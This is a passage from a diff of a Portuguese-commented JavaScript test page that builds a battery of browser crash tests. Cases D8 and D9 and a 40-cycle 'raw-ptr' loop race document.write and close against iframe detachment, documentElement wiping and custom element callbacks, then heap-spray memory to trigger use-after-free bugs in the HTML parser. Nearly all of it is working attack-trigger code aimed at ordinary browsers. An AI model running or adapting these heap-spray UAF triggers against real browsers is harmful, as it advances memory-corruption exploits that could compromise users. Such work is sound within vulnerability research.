+          destroyIframe(iframe);
+        }
+      }
+    },
+
+// D8: window.stop() + detach iframe sem refs + GC durante close()
+    {
+      name: "D8. [LOADER/FRAME] window.stop() + detach iframe + drop refs + GC dentro de close()",
+      cls: "danger",
+      fn: function testWindowStopDetach() {
+        var iframe = document.createElement('iframe');
+        iframe.style.display = 'none';
+        document.body.appendChild(iframe);
+        var win = iframe.contentWindow;
+        var doc = win.document;
+        doc.open();
+        var reentered = false;
+
+        try {
+          win.__d8Reentered = false;
+          win.__killSelf = function() {
+            try { window.stop(); } catch (e) {}
+            try { document.execCommand && document.execCommand('Stop'); } catch (e) {}
+            try { iframe.src = 'about:blank'; } catch (e) {}
+            try { if (iframe.parentNode) iframe.parentNode.removeChild(iframe); } catch (e) {}
+            heapSpray(180, 0x8888);
+          };
+
+          doc.write(
+            '<div id="x">X' +
+            '<script>' +
+            'Promise.resolve().then(function() {' +
+            '  window.__d8Reentered = !window.__d8Done;' +
+            '  try {' +
+            '    var de = document.documentElement;' +
+            '    if (de) { document.adoptNode(de); de.innerHTML = ""; de.remove(); }' +
+            '    if (typeof window.__killSelf === "function") window.__killSelf();' +
+            '  } catch(e) {}' +
+            '});' +
+            '<\/script>' +
+            '</div>'
+          );
+          doc.close();
+          win.__d8Done = true;
+          reentered = win.__d8Reentered;
+
+          if (reentered) {
+            log('RAW-PTR/REENTRANCY [' + this.name + ']: window.stop()+detach+documentElement wipe durante close()!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          doc = null;
+          win = null;
+          destroyIframe(iframe);
+          heapSpray(80, 0x8889);
+        }
+      }
+    },
+
+    // D9: Custom Element connectedCallback + attributeChangedCallback recursivo SEM open()
+    {
+      name: "D9. [CE CALLBACK RAW] connected/attributeChangedCallback + clone/remove SEM open()",
+      cls: "ce",
+      fn: function testCeCallbacksRaw() {
+        if (typeof customElements === 'undefined') {
+          log('SKIP [' + this.name + ']: customElements indisponível.', 'log-warn');
+          return null;
+        }
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
+
+        try {
+          doc.write(
+            '<script>' +
+            'window.__d9Cb = 0;' +
+            'window.__d9Reentered = false;' +
+            'class XCbRaw extends HTMLElement {' +
+            '  static get observedAttributes() { return ["data-k"]; }' +
+            '  attributeChangedCallback() {' +
+            '    window.__d9Cb++;' +
+            '    if (window.__d9Cb < 25) {' +
+            '      try { this.setAttribute("data-k", String(window.__d9Cb)); } catch(e){}' +
+            '      try { this.cloneNode(true); } catch(e){}' +
+            '      try { if (window.__d9Cb === 20) { var de = document.documentElement; if (de) { document.adoptNode(de); de.innerHTML = ""; de.remove(); } } } catch(e){}' +
+            '    }' +
+            '  }' +
+            '  connectedCallback() {' +
+            '    try { this.remove(); this.setAttribute("data-k", "conn"); } catch(e){}' +
+            '  }' +
+            '}' +
+            'customElements.define("x-cb-raw", XCbRaw);' +
+            'Promise.resolve().then(function() {' +
+            '  if (window.__d9Cb === 0) {' +
+            '    window.__d9Reentered = true;' +
+            '    try {' +
+            '      var el = document.createElement("x-cb-raw");' +
+            '      el.setAttribute("data-k", "pre");' +
+            '      document.adoptNode(el);' +
+            '      document.body && document.body.appendChild(el);' +
+            '      var els = document.querySelectorAll("x-cb-raw");' +
+            '      for (var i = 0; i < els.length; i++) {' +
+            '        try { customElements.upgrade(els[i]); } catch(e){}' +
+            '      }' +
+            '      els = null;' +
+            '    } catch(e){}' +
+            '  }' +
+            '});' +
+            'document.write("<x-cb-raw id=\\"cb\\" data-k=\\"init\\"></x-cb-raw>");' +
+            '<\/script>'
+          );
+          doc.close();
+          reentered = win.__d9Reentered;
+          heapSpray(160, 0x9999);
+
+          if (reentered) {
+            log('RAW-PTR/REENTRANCY [' + this.name + ']: Callbacks CE mutaram atributos/clone/documentElement SEM open() (cb=' + win.__d9Cb + ')!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância CE callbacks.', 'log-pass');
             return true;
           }
         } catch (e) {
@@ -636,7 +666,6 @@
     }
   ];
 
-  // Botões
   TESTS.forEach(function(t) {
     var btn = document.createElement('button');
     btn.textContent = '▶ ' + t.name;
@@ -656,7 +685,7 @@
   });
 
   window.runAll = function() {
-    log('=== EXECUTANDO BATERIA V3 ===', 'log-info');
+    log('=== EXECUTANDO BATERIA V4 ===', 'log-info');
     for (var i = 0; i < TESTS.length; i++) {
       var t = TESTS[i];
       log('--- Iniciando: ' + t.name + ' ---', 'log-info');
@@ -666,79 +695,72 @@
         log('UNCAUGHT/CRASH [' + t.name + ']: ' + e, 'log-fail');
       }
     }
-    log('=== BATERIA V3 CONCLUÍDA ===', 'log-info');
+    log('=== BATERIA V4 CONCLUÍDA ===', 'log-info');
   };
 
-  // Loop massivo focado em Module + CE + Parser + GC
-  window.runMassiveUafLoop = function() {
-    log('=== LOOP UAF PROFUNDO + GC (30 CICLOS) ===', 'log-fail');
+  window.runRawPtrLoop = function() {
+    log('=== LOOP RAW-PTR + GC (40 CICLOS) ===', 'log-fail');
     var cycle = 0;
-
-    function nextCycle() {
+    function step() {
       cycle++;
-      var i;
-      for (i = 0; i < 3; i++) {
+      for (var k = 0; k < 3; k++) {
         var sb = createSandboxIframe();
         var iframe = sb.iframe, doc = sb.doc, win = sb.win;
         try {
-          win.__kill = function() {
-            try {
-              iframe.src = 'about:blank';
-              destroyIframe(iframe);
-            } catch (e) {}
-            multiBucketSpray(60, 0x1000 + cycle);
-          };
-
           doc.write(
+            '<form id="lf"><input>' +
             '<table><tr><td>' +
             '<script>' +
             'try {' +
-            '  if (typeof customElements !== "undefined" && !window.__d) {' +
-            '    window.__d = true;' +
-            '    class XL extends HTMLElement {' +
+            '  if (typeof customElements !== "undefined" && !window.__ld) {' +
+            '    window.__ld = true;' +
+            '    class XLoopRaw extends HTMLElement {' +
             '      constructor() {' +
             '        super();' +
-            '        if (!window.__c) {' +
-            '          window.__c = true;' +
-            '          try { this.cloneNode(true); this.remove(); document.open(); document.write("<b>X</b>"); } catch(e){}' +
+            '        if (!window.__lc) {' +
+            '          window.__lc = true;' +
+            '          try { this.cloneNode(true); this.remove(); } catch(e){}' +
+            '          try { var de = document.documentElement; if (de) { document.adoptNode(de); de.innerHTML=""; de.remove(); } } catch(e){}' +
             '        }' +
             '      }' +
             '    }' +
-            '    customElements.define("x-loop-uaf", XL);' +
+            '    customElements.define("x-loop-raw", XLoopRaw);' +
             '  }' +
             '} catch(e){}' +
             'Promise.resolve().then(function(){' +
             '  try {' +
+            '    var f = document.getElementById("lf");' +
+            '    if (f) { document.adoptNode(f); f.innerHTML=""; f.remove(); }' +
             '    var t = document.querySelector("table");' +
-            '    if (t) { document.adoptNode(t); t.innerHTML=""; }' +
-            '    document.open();' +
-            '    document.write("<x-loop-uaf></x-loop-uaf>");' +
-            '    if (typeof window.__kill === "function") window.__kill();' +
-            '    location.replace("about:blank");' +
+            '    if (t) { document.adoptNode(t); t.innerHTML=""; t.remove(); }' +
+            '    var de = document.documentElement;' +
+            '    if (de) { document.adoptNode(de); de.innerHTML=""; de.remove(); }' +
+            '    f=null; t=null; de=null;' +
             '  } catch(e){}' +
             '});' +
-            'document.write("<x-loop-uaf id=\\"l1\\"></x-loop-uaf>");' +
-            '<\/script>'
+            'document.write("<x-loop-raw></x-loop-raw>");' +
+            '<\/script>' +
+            '</td></tr></table></form>'
           );
           doc.close();
+          heapSpray(50, 0x2000 + cycle);
         } catch (e) {
           log('CATCH ciclo ' + cycle + ': ' + e, 'log-warn');
         } finally {
           destroyIframe(iframe);
         }
       }
-
-      if (cycle % 5 === 0) log('Loop UAF: ciclo ' + cycle + '/30 concluído...', 'log-warn');
-      if (cycle < 30) {
-        setTimeout(nextCycle, 25);
+      if (cycle % 5 === 0) log('Raw-Ptr loop: ciclo ' + cycle + '/40...', 'log-warn');
+      if (cycle < 40) {
+        setTimeout(step, 20);
       } else {
-        log('=== LOOP UAF FINALIZADO ===', 'log-pass');
+        log('=== LOOP RAW-PTR FINALIZADO ===', 'log-pass');
       }
     }
-    nextCycle();
+    step();
   };
 
-  log('Bateria v3 pronta (foco em UAF interno + Module/CE/Parser/GC).', 'log-info');
+  log('Bateria v4 pronta (Raw Ptr / Parser Resume UAF).', 'log-info');
 })();
 </script>
 </body>
